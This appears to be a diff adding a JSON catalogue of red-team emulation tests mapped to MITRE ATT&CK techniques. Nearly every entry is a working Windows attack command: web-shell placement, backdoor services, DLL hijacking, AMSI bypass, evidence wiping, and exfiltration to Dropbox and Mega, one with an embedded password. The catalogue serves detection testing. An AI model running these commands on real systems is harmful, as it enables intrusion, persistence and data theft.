@@ -1,0 +1,245 @@
+[
+    {
+        "id": "4f7d21c9-ea31-4943-ad8a-efbbeeccdd7d",
+        "tactic": "resource-development",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Planting Modified Sysinternals Utilities",
+        "command": "iwr -uri \"https://download.sysinternals.com/files/SysinternalsSuite.zip\" -outfile SysInternalsSuite.zip;\nExpand-Archive -Path SysInternalsSuite.zip -DestinationPath \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\" -Force;\n\nif (! $?) {\n  write-host \"Error moving files to #{profile_user}\\Downloads\";\n  exit 1;\n}\n\nMove-Item Modified-SysInternalsSuite.zip \"C:\\Users\\#{profile_user}\\Downloads\" -Force;\nExpand-Archive -LiteralPath \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" -DestinationPath \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\" -Force;\n\nif (! $?) {\n  write-host \"Error expanding files to #{profile_user}\\Downloads\";\n  exit 1;\n}\n\n$dir_exists=Test-Path -path \"C:\\Program Files\\SysInternalsSuite\";\nif ($dir_exists -eq $true) {\n  write-host \"[*] SysInternalsSuite folder exists within \\\"C:\\Program Files\\\", copying over payloads then removing folder from Downloads.\";\n  Move-Item -path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n  Move-Item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n} else {\n  mkdir \"C:\\Program Files\\SysInternalsSuite\";\n  Copy-Item -Path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n  Copy-Item -Path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\\\\*\" -Destination \"C:\\Program Files\\SysInternalsSuite\\\\\" -Force;\n}\n\nif (test-path -path \"SysInternalsSuite.zip\") {\n  Remove-Item -path \"filesystem::SysInternalsSuite.zip\" -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" ) {\n  remove-item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite.zip\" -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\") {\n  remove-item -path \"C:\\Users\\#{profile_user}\\Downloads\\Modified-SysInternalsSuite\" -recurse -force;\n}\n\nif (test-path -path \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\") {\n  Remove-Item -path  \"C:\\Users\\#{profile_user}\\Downloads\\SysInternalsSuite\" -recurse -force;\n}\n\nSet-Location -path \"C:\\Program Files\\SysInternalsSuite\";\nif ($?) {\n  gci;\n  write-host \"[*] Successfully planted files\"\n} else {\n  write-host \"[!] Error downloading and planting modified system tools.\"\n}",
+        "description": "Uploading payloads masquerading as via modified SysInternalsSuite"
+    },
+    {
+        "id": "54c38ee228aa6580e751c5b3486abc80",
+        "tactic": "execution",
+        "techniqueName": "System Services: Service Execution",
+        "techniqueId": "T1569.002",
+        "name": "Pipe Creation - PsExec Tool Execution From Suspicious Locations",
+        "command": "cd C:\\Users\\Public\\Temp\\ ; .\\PsExec.exe -i -s cmd  -accepteula",
+        "description": "Requires PsExec tool installed. BlackCat Ransomeware tried to propagate by creating pipe using PsExec process executing from suspicious locations (In the particular case the legitimate PsExec executable is embedded within the Windows variant and is dropped in the victim\u2019s %TEMP% directory). pon successful execution, PsExec will be executed from suspicious location and create a new pipe to execute CMD."
+    },
+    {
+        "id": "95727b87-175c-4a69-8c7a-a5d82746a753",
+        "tactic": "execution",
+        "techniqueName": "System Services: Service Execution",
+        "techniqueId": "T1569.002",
+        "name": "Service Creation",
+        "command": "sc.exe \\\\#{remote.host.fqdn} create sandsvc start= demand error= ignore binpath= \"cmd /c start C:\\Users\\Public\\s4ndc4t.exe -server #{server} -v -originLinkID #{origin_link_id}\" displayname= \"Sandcat Execution\";\nsc.exe \\\\#{remote.host.fqdn} start sandsvc;\nStart-Sleep -s 15;\nGet-Process -ComputerName #{remote.host.fqdn} s4ndc4t;",
+        "description": "Create a service named \"sandsvc\" to execute remote 54ndc57 binary named \"s4ndc4t.exe\""
+    },
+    {
+        "id": "f7b58d2d5452b2ee0ce406655eb48697",
+        "tactic": "execution",
+        "techniqueName": "System Services: Service Execution",
+        "techniqueId": "T1569.002",
+        "name": "Snake Malware Service Create",
+        "command": "sc.exe create \"WerFaultSvc\" binPath= \"$env:windir\\WinSxS\\x86_microsoft-windows-errorreportingfaults_31bf3856ad364e35_4.0.9600.16384_none_a13f7e283339a050\\WerFault.exe\" DisplayName= \"WerFault Service\" start= auto",
+        "description": "The following Atomic Test will create a new service named WerFaultSvc with a binary path of WinSxS\\x86_microsoft-windows-errorreportingfaults_31bf3856ad364e35_4.0.9600.16384_none_a13f7e283339a050\\WerFault.exe.\nThis was recently seen in the Snake Malware report. \nUpon execution, sc.exe will create a new service named WerFaultSvc with a bin path \\WinSxS\\x86_microsoft-windows-errorreportingfaults_31bf3856ad364e35_4.0.9600.16384_none_a13f7e283339a050\\WerFault.exe and a display name of WerFault Service.\n[Snake Malware - CISA](https://media.defense.gov/2023/May/09/2003218554/-1/-1/0/JOINT_CSA_HUNTING_RU_INTEL_SNAKE_MALWARE_20230509.PDF)  \n"
+    },
+    {
+        "id": "7aaecfb7-a1eb-477c-8d53-ab3009389623",
+        "tactic": "persistence",
+        "techniqueName": "Server Software Component: Web Shell",
+        "techniqueId": "T1505.003",
+        "name": "OilRig Copy webshell to WATERFALLS",
+        "command": "copy C:\\Users\\Public\\contact.aspx \"\\\\#{second.target.ip}\\C$\\Program Files\\Microsoft\\Exchange Server\\V15\\ClientAccess\\exchweb\\ews\\\"",
+        "description": "contact.aspx is copied from THEBLOCK to WATERFALL to the Exchange Web Services directory. This ability implements Step 4.A.3.  \n"
+    },
+    {
+        "id": "52771610-2322-44cf-816b-a7df42b4c086",
+        "tactic": "persistence",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "Replace a service binary with alternate binary",
+        "command": "$s = Get-Service -Name #{host.service.modifiable};\nif ($s.status -ne 'Stopped') { Stop-Service $s };\n$exe = (Get-ItemProperty -Path \"HKLM:\\System\\CurrentControlSet\\Services\\#{host.service.modifiable}\").ImagePath.split()[0];\n$path = (Resolve-Path $exe).Path;\nCopy-Item -Path $path -Destination ($path + \".saved\");\nCopy-Item -Path \"C:\\Windows\\System32\\snmptrap.exe\" -Destination $path",
+        "description": "This is an example technique. snmptrap.exe should be changed in the command\nbelow with the new desired service binary. Depending on the value of\nhost.service.modifiable this ability can damage the target system.\n"
+    },
+    {
+        "id": "05e196af93cbb6b7a572cd3daf30ad66",
+        "tactic": "persistence",
+        "techniqueName": "Server Software Component: Web Shell",
+        "techniqueId": "T1505.003",
+        "name": "Web Shell Written to Disk",
+        "command": "xcopy /I /Y \"PathToAtomicsFolder\\T1505.003\\src\" C:\\inetpub\\wwwroot",
+        "description": "This test simulates an adversary leveraging Web Shells by simulating the file modification to disk.\nIdea from APTSimulator.\ncmd.aspx source - https://github.com/tennc/webshell/blob/master/fuzzdb-webshell/asp/cmd.aspx\n"
+    },
+    {
+        "id": "ab48e12f-def0-40a4-b3d9-ad958f45202a",
+        "tactic": "privilege-escalation",
+        "techniqueName": "Hijack Execution Flow - DLL Search Order Hijacking",
+        "techniqueId": "T1574.001",
+        "name": "Privilege Escalation",
+        "command": "robocopy BOOSTWRITE.dll C:\\\\Windows\\\\Syswow64\\\\srrstr.dll &&\ncmd.exe /c \"C:\\\\Windows\\\\Syswow64\\\\SystemPropertiesAdvanced.exe\"",
+        "description": "Perform DLL hijack to escalate privileges."
+    },
+    {
+        "id": "4bedbd9b-a570-4f9f-b78a-2f7f99ad5e92",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Artifact Cleanup",
+        "command": "Remove-Item -Path \"$env:USERPROFILE\\Downloads\\*.pfx\" -Force;\nRemove-Item -Path \"$env:USERPROFILE\\Downloads\\*.bmp\" -Force;\nRemove-Item -Path \"$env:USERPROFILE\\Downloads\\*.png\" -Force;\nif (test-path -path \"$env:APPDATA\\OfficeSupplies.7z\") {\n    Remove-Item -Path \"$env:APPDATA\\OfficeSupplies.7z\" -Force; write-host \"[+] Successfully removed OfficeSupplies.7z\";\n} else {\n    write-host \"[!] File did not exist to be removed!\";\n}\n\nif (get-job -name \"Keystrokes\" -ErrorAction SilentlyContinue) {\n    Remove-Job -Name \"Keystrokes\";\n    if ($?) {\n        write-host \"[+] Job \\\"Keystrokes\\\" was remove.\";\n    }\n} else {\n    write-host \"[!] Job \\\"Keystrokes\\\" did not exist.\";\n}\n\nif (get-job -Name \"Screenshot\" -ErrorAction SilentlyContinue) {\n    Remove-Job -Name \"Screenshot\" -Force;\n    write-host \"[+] Job \\\"screenshot\\\" was removed.\";\n} else {\n    write-host \"[*] Job \\\"screenshot\\\" does not exist, thus was not removed.\";\n}\nremove-item upload.ps1 -Force;",
+        "description": "Delete file artifacts left from the operation."
+    },
+    {
+        "id": "9b5b5aec-32ff-4d74-8555-727b50ab15f6",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Artifact Cleanup - Delete Files",
+        "command": "if (! $(test-path -path \"C:\\Program Files\\SysInternalsSuite\";)) {\n  write-host \"[!] The path C:\\Program Files\\SysInternalsSuite does not exist. Execution has stopped.\";\n  exit 1;\n}\nSet-Location -path \"C:\\Program Files\\SysInternalsSuite\";\ngci $env:userprofile\\Desktop;\n.\\sdelete64.exe /accepteula \"$env:USERPROFILE\\Desktop\\\u202ecod.3aka3.scr\";\n.\\sdelete64.exe /accepteula \"$env:APPDATA\\Draft.Zip\";\n.\\sdelete64.exe /accepteula \"$env:USERPROFILE\\Downloads\\SysInternalsSuite.zip\";",
+        "description": "Cleanup files related to Operation"
+    },
+    {
+        "id": "208b021b-c79a-4176-8ad1-3af99ed50c6f",
+        "tactic": "defense-evasion",
+        "techniqueName": "Indicator Removal on Host: File Deletion",
+        "techniqueId": "T1070.004",
+        "name": "Artifact Cleanup - Delete Staged Files",
+        "command": "if (!$(test-path -path \"C:\\Program Files\\SysInternalsSuite\")) {\n  mkdir \"C:\\Program Files\\SysInternalsSuite\";\n}\nset-location \"C:\\Program Files\\SysInternalsSuite\";\n\nif (!$(test-path -path \"sdelete64.exe\")) {\n  iwr -uri \"https://download.sysinternals.com/files/SDelete.zip\" -outfile sdelete64.zip;\n  Expand-Archive sdelete64.zip -force;\n}\ncopy sdelete64.exe C:\\Windows\\Temp\\;\ncd C:\\Windows\\Temp\\ ;\n.\\sdelete64.exe /accepteula C:\\Windows\\Temp\\Rar.exe;\n.\\sdelete64.exe /accepteula C:\\Users\\#{profile_user}\\AppData\\Roaming\\working.zip;\n.\\sdelete64.exe /accepteula C:\\Users\\#{profile_user}\\Desktop\\working.zip;\nremove-item C:\\Windows\\Temp\\sdelete64.exe -force;",
+        "description": "Cleanup files related to Operation"
+    },
+    {
+        "id": "6fe8f0c1c175fd3a5fb1d384114f5ecf",
+        "tactic": "defense-evasion",
+        "techniqueName": "Obfuscated Files or Information: Encrypted/Encoded File",
+        "techniqueId": "T1027.013",
+        "name": "Decode Eicar File and Write to File",
+        "command": "$encodedString = \"WDVPIVAlQEFQWzRcUFpYNTQoUF4pN0NDKTd9JEVJQ0FSLVNUQU5EQVJELUFOVElWSVJVUy1URVNULUZJTEUhJEgrSCo=\"; $bytes = [System.Convert]::FromBase64String($encodedString); $decodedString = [System.Text.Encoding]::UTF8.GetString($bytes); $decodedString | Out-File T1027.013_decodedEicar.txt",
+        "description": "Decode the eicar value, and write it to file, for AV/EDR to try to catch."
+    },
+    {
+        "id": "50d113ae2c74422d2d0fb1cc7720343d",
+        "tactic": "defense-evasion",
+        "techniqueName": "Obfuscated Files or Information: Encrypted/Encoded File",
+        "techniqueId": "T1027.013",
+        "name": "Decrypt Eicar File and Write to File",
+        "command": "$encryptedString = \"76492d1116743f0423413b16050a5345MgB8AGkASwA0AHMAbwBXAFoAagBkAFoATABXAGIAdAA5AFcAWAB1AFMANABVAEEAPQA9AHwAZQBjAGMANgAwADQAZAA0AGQAMQAwADUAYgA4ADAAMgBmADkAZgBjADEANQBjAGMANQBiAGMANwA2AGYANQBmADUANABhAGIAYgAyAGMANQA1AGQAMgA5ADEANABkADUAMgBiAGMANgA2AGMAMAAxADUAZABjADAAOABjAGIANAA1ADUANwBjADcAZQBlAGQAYgAxADEAOQA4AGIAMwAwADMANwAwADAANQA2ADQAOAA4ADkAZgA4ADMAZQA4ADgAOQBiAGEAMAA2ADMAMQAyADYAMwBiAGUAMAAxADgANAA0ADYAOAAxADQANQAwAGUANwBkADkANABjADcANQAxADgAYQA2ADMANQA4AGIAYgA1ADkANQAzAGIAMwAxADYAOAAwADQAMgBmADcAZQBjADYANQA5AGIANwBkADUAOAAyAGEAMgBiADEAMQAzAGQANABkADkAZgA3ADMAMABiADgAOQAxADAANAA4ADcAOQA5ADEAYQA1ADYAZAAzADQANwA3AGYANgAyADcAMAAwADEAMQA4ADEAZgA5ADUAYgBmAGYANQA3ADQAZQA4AGUAMAAxADUANwAwAGQANABiADMAMwA2ADgANwA0AGIANwAyADMAMQBhADkAZABhADEANQAzADQAMgAzADEANwAxADAAZgAxADkAYQA1ADEAMQA=\"; $key = [byte]1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30,31,32; $decrypt = ConvertTo-SecureString -String $encryptedString -Key $key; $decryptedString = [Runtime.InteropServices.Marshal]::PtrToStringBSTR([Runtime.InteropServices.Marshal]::SecureStringToBSTR($decrypt)); $decryptedString | out-file T1027.013_decryptedEicar.txt",
+        "description": "Decrypt the eicar value, and write it to file, for AV/EDR to try to catch."
+    },
+    {
+        "id": "029770bd7c3a403daeab3af692af0046",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Masquerade as a built-in system executable",
+        "command": "Add-Type -TypeDefinition @'; public class Test {;     public static void Main(string[] args) {;         System.Console.WriteLine(\"tweet, tweet\");     }; }; '@ -OutputAssembly \"$Env:windir\\Temp\\svchost.exe\"; Start-Process -FilePath \"$Env:windir\\Temp\\svchost.exe\"",
+        "description": "Launch an executable that attempts to masquerade as a legitimate executable.\n"
+    },
+    {
+        "id": "a4b14c10-49aa-4ae4-b165-d5a37364fe62",
+        "tactic": "defense-evasion",
+        "techniqueName": "Masquerading: Match Legitimate Name or Location",
+        "techniqueId": "T1036.005",
+        "name": "Staging files for PowerShell module imports",
+        "command": "if (! $(test-path -path \"C:\\Program Files\\SysInternalsSuite\")) {\n  write-host \"[!] The path C:\\Program Files\\SysInternalsSuite does not exist. Execution has stopped.\";\n  exit 1;\n}\n\nSet-Location -path \"C:\\Program Files\\SysInternalsSuite\";\nif (test-path -path \".\\psversion.txt\" ) {\n  move-item .\\psversion.txt psversion.ps1 -Force;\n}\n  write-host \"[+] File psversion.ps1 staged to be imported.\"",
+        "description": "Renaming psversion.txt to psversion.txt to be imported"
+    },
+    {
+        "id": "f6a85e32c9ae92a1addb45d4663043e9",
+        "tactic": "collection",
+        "techniqueName": "Archive Collected Data: Archive via Utility",
+        "techniqueId": "T1560.001",
+        "name": "Compress Data and lock with password for Exfiltration with 7zip",
+        "command": "if not exist \"%ProgramFiles%\\7-zip\\7z.exe\"  ( call ) ELSE ( echo Downloading 7-zip installer && bitsadmin /transfer myDownloadJob /download /priority normal \"https://www.7-zip.org/a/7z2301-x64.exe\" %TEMP%\\7zip.exe && %TEMP%\\7zip.exe /S ) &&   &&  mkdir $PathToAtomicsFolder\\T1560.001\\victim-files && cd $PathToAtomicsFolder\\T1560.001\\victim-files && echo \"This file will be encrypted\" > .\\encrypted_file.txt && \"%ProgramFiles%\\7-zip\\7z.exe\" u archive.7z *txt -pblue && dir",
+        "description": "Note: This test requires 7zip installation\n"
+    },
+    {
+        "id": "b42bac313bde7e1641452628af72b915",
+        "tactic": "collection",
+        "techniqueName": "Archive Collected Data: Archive via Utility",
+        "techniqueId": "T1560.001",
+        "name": "Compress Data for Exfiltration With Rar",
+        "command": "if not exist \"%programfiles%/WinRAR/Rar.exe\"  ( call ) ELSE ( echo Downloading Winrar installer && bitsadmin /transfer myDownloadJob /download /priority normal \"https://www.win-rar.com/fileadmin/winrar-versions/winrar/th/winrar-x64-580.exe\" %TEMP%\\winrar.exe && %TEMP%\\winrar.exe /S ) &&   &&  \"%programfiles%/WinRAR/Rar.exe\" a -r %USERPROFILE%\\T1560.001-data.rar %USERPROFILE%\\*.txt",
+        "description": "An adversary may compress data (e.g., sensitive documents) that is collected prior to exfiltration.\nWhen the test completes you should find the txt files from the %USERPROFILE% directory compressed in a file called T1560.001-data.rar in the %USERPROFILE% directory \n"
+    },
+    {
+        "id": "36ee81903cf3f729dfa31344b85b94c7",
+        "tactic": "command-and-control",
+        "techniqueName": "Application Layer Protocol: Web Protocols",
+        "techniqueId": "T1071.001",
+        "name": "Malicious User Agents - CMD",
+        "command": "C:\\Windows\\System32\\Curl.exe -s -A \"HttpBrowser/1.0\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"Wget/1.9+cvs-stable (Red Hat modified)\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"Opera/8.81 (Windows NT 6.0; U; en)\" -m3 www.google.com >nul 2>&1 && C:\\Windows\\System32\\Curl.exe -s -A \"*<|>*\" -m3 www.google.com >nul 2>&1",
+        "description": "This test simulates an infected host beaconing to command and control. Upon execution, no out put will be displayed. \nUse an application such as Wireshark to record the session and observe user agent strings and responses.\n\nInspired by APTSimulator - https://github.com/NextronSystems/APTSimulator/blob/master/test-sets/command-and-control/malicious-user-agents.bat\n"
+    },
+    {
+        "id": "ef2c951840423ba90c208867dcf89c87",
+        "tactic": "command-and-control",
+        "techniqueName": "Application Layer Protocol: Web Protocols",
+        "techniqueId": "T1071.001",
+        "name": "Malicious User Agents - Powershell",
+        "command": "Invoke-WebRequest www.google.com -UserAgent \"HttpBrowser/1.0\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"Wget/1.9+cvs-stable (Red Hat modified)\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"Opera/8.81 (Windows NT 6.0; U; en)\" | out-null; Invoke-WebRequest www.google.com -UserAgent \"*<|>*\" | out-null",
+        "description": "This test simulates an infected host beaconing to command and control. Upon execution, no output will be displayed. \nUse an application such as Wireshark to record the session and observe user agent strings and responses.\n\nInspired by APTSimulator - https://github.com/NextronSystems/APTSimulator/blob/master/test-sets/command-and-control/malicious-user-agents.bat\n"
+    },
+    {
+        "id": "2f90d4de-2612-4468-9251-b220e3727452",
+        "tactic": "exfiltration",
+        "techniqueName": "Archive Collected Data: Archive via Utility",
+        "techniqueId": "T1560.001",
+        "name": "Compress Git Repository",
+        "command": "tar -czf #{host.dir.git}.tar.gz -C #{host.dir.git} *; Write-Host #{host.dir.git}.tar.gz; exit 0;",
+        "description": "This ability will compress a given git repository."
+    },
+    {
+        "id": "3ce95a28-25fc-4a7e-a0cd-0fdb190e2081",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfil Compressed Archive to Dropbox",
+        "command": "$SourceFile = (Get-Item #{host.dir.compress});\n$RemoteName = \"$(Get-Date -Format yyyymmddhhmmss)-exfil-#{paw}-$($SourceFile.name)\";\n$TargetFilePath = \"/#{dropbox.target.dir}/$RemoteName\";\n$ApiKey = \"#{dropbox.api.key}\";\n\n$url = \"https://content.dropboxapi.com/2/files/upload\";\n\n$file = [IO.File]::ReadAllBytes($SourceFile);\n[net.httpWebRequest] $req = [net.webRequest]::create($url);\n\n$arg = '{ \"path\": \"' + $TargetFilePath + '\", \"mode\": \"add\", \"autorename\": true, \"mute\": false }';\n$authorization = \"Bearer \" + $ApiKey;\n\n$req.method = \"POST\";\n$req.Headers.Add(\"Authorization\", $authorization);\n$req.Headers.Add(\"Dropbox-API-Arg\", $arg);\n$req.ContentType = 'application/octet-stream';\n$req.ContentLength = $file.length;\n$req.TimeOut = 50000;\n$req.KeepAlive = $true;\n$req.Headers.Add(\"Keep-Alive: 300\");\n$reqst = $req.getRequestStream();\n$reqst.write($file, 0, $file.length);\n$reqst.flush();\n$reqst.close();\n\n[net.httpWebResponse] $res = $req.getResponse();\n$resst = $res.getResponseStream();\n$sr = new-object IO.StreamReader($resst);\n$result = $sr.ReadToEnd();\n$result;\n$res.close();",
+        "description": "This will exfiltrate an archive to Dropbox."
+    },
+    {
+        "id": "dd4d3d6f-be0a-4d80-ada2-0b7f3228d2dc",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfil Compressed Archive to S3 via Golang",
+        "command": "s3upload \"#{host.dir.compress}\" \"#{s3.source.region}\" \"#{s3.source.name}\" \"aws-#{paw}-compressed\" 45s",
+        "description": "Use the AWS SDK for GoLang to upload the compressed archive to the provided S3 bucket.\nIt is assumed that the current user credentials have the proper permissions to write to the target S3 bucket.\nRequires the agent to be compiled with the native_aws extension.\nTimeout set to 45 seconds.\n"
+    },
+    {
+        "id": "9995c62a6263a14ae3b60fe2bb52e67a",
+        "tactic": "exfiltration",
+        "techniqueName": "Exfiltration Over Web Service: Exfiltration to Cloud Storage",
+        "techniqueId": "T1567.002",
+        "name": "Exfiltrate data with rclone to cloud Storage - Mega (Windows)",
+        "command": "New-Item $env:appdata\\rclone -ItemType directory; New-Item $env:appdata\\rclone\\rclone.conf; cd \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1567.002\\rclone-v*\\\"; .\\rclone.exe config create T1567002 mega; set-Content $env:appdata\\rclone\\rclone.conf \"[T1567002] `n type = mega `n user = atomictesting@outlook.com `n pass = vmcjt1A_LEMKEXXy0CKFoiFCEztpFLcZVNinHA\"; .\\rclone.exe copy --max-size 1700k \"PathToAtomicsFolder\\..\\ExternalPayloads\\T1567.002\" T1567002:test -v",
+        "description": "This test uses rclone to exfiltrate data to a remote cloud storage instance. (Mega)\nSee https://thedfirreport.com/2022/06/16/sans-ransomware-summit-2022-can-you-detect-this/\n"
+    },
+    {
+        "id": "63bbedafba2f541552ac3579e9e3737b",
+        "tactic": "other",
+        "techniqueName": "Hijack Execution Flow: DLL",
+        "techniqueId": "T1574.001",
+        "name": "DLL Search Order Hijacking - amsi.dll",
+        "command": "copy %windir%\\System32\\windowspowershell\\v1.0\\powershell.exe %APPDATA%\\updater.exe && copy %windir%\\System32\\amsi.dll %APPDATA%\\amsi.dll && %APPDATA%\\updater.exe -Command exit",
+        "description": "Adversaries can take advantage of insecure library loading by PowerShell to load a vulnerable version of amsi.dll in order to bypass AMSI (Anti-Malware Scanning Interface)\nhttps://enigma0x3.net/2017/07/19/bypassing-amsi-via-com-server-hijacking/\n\nUpon successful execution, powershell.exe will be copied and renamed to updater.exe and load amsi.dll from a non-standard path.\n"
+    },
+    {
+        "id": "ce052e46b64d66a781461505d9e94451",
+        "tactic": "other",
+        "techniqueName": "Hijack Execution Flow: DLL",
+        "techniqueId": "T1574.001",
+        "name": "DLL Search Order Hijacking,DLL Sideloading Of KeyScramblerIE.DLL Via KeyScrambler.EXE",
+        "command": "Write-Host 1.Downloading KeyScrambler from official website to temp directory; Invoke-WebRequest -Uri \"https://download.qfxsoftware.com/download/latest/KeyScrambler_Setup.exe\" -OutFile $env:Temp\\KeyScrambler_Setup.exe; Write-Host 2.Installing KeyScrambler with KeyScrambler_Setup.exe from temp directory; Start-Process -FilePath $env:Temp\\KeyScrambler_Setup.exe -ArgumentList /S -Wait; Write-Host 3.Copying KeyScrambler.exe to temp folder,to avoid permission issues, which calls KeyScramblerIE.dll in CWD i.e. temp; Copy-Item \"C:\\Program Files (x86)\\KeyScrambler\\KeyScrambler.exe\" -Destination $env:TEMP\\KeyScrambler.exe; Write-Host 4.Executing KeyScrambler.exe, you should see a popup of missing KeyScramblerIE.dll, you can close this popup; Start-Process -FilePath $env:Temp\\KeyScrambler.exe; Write-Host 5.A modified KeyScramblerIE.dll can be copied to temp, which can be misused by Attacker",
+        "description": "Various threat actors and malware have been found side loading a masqueraded \"KeyScramblerIE.dll\" through \"KeyScrambler.exe\", which can load further executables embedded in modified KeyScramblerIE.dll file.\n"
+    },
+    {
+        "id": "7030b003cc5646c7cc83410d2f057575",
+        "tactic": "other",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "Service Installation PowerShell",
+        "command": "New-Service -Name \"AtomicTestService_PowerShell\" -BinaryPathName \"411da5_AtomicService.exe\"; Start-Service -Name \"AtomicTestService_PowerShell\"",
+        "description": "Installs A Local Service via PowerShell.\nUpon successful execution, powershell will download `AtomicService.exe` from github. Powershell will then use `New-Service` and `Start-Service` to start service. Results will be displayed.\n"
+    },
+    {
+        "id": "fe6f1003e9f57dd003855a7a283c2d37",
+        "tactic": "other",
+        "techniqueName": "Create or Modify System Process: Windows Service",
+        "techniqueId": "T1543.003",
+        "name": "TinyTurla backdoor service w64time",
+        "command": "copy \"$PathToAtomicsFolder\\T1543.003\\bin\\w64time.dll\" %systemroot%\\system32\\ && sc create W64Time binPath= \"c:\\Windows\\System32\\svchost.exe -k TimeService\" type= share start=auto && sc config W64Time DisplayName= \"Windows 64 Time\" && sc description W64Time \"Maintain date and time synch on all clients and services in the network\" && reg add \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Svchost\" /v TimeService /t REG_MULTI_SZ /d \"W64Time\" /f && reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\W64Time\\Parameters\" /v ServiceDll /t REG_EXPAND_SZ /d \"%systemroot%\\system32\\w64time.dll\" /f && sc start W64Time",
+        "description": "It's running Dll as service to emulate the TinyTurla backdoor\n\n[Related Talos Blog](https://blog.talosintelligence.com/2021/09/tinyturla.html)\n"
+    }
+]
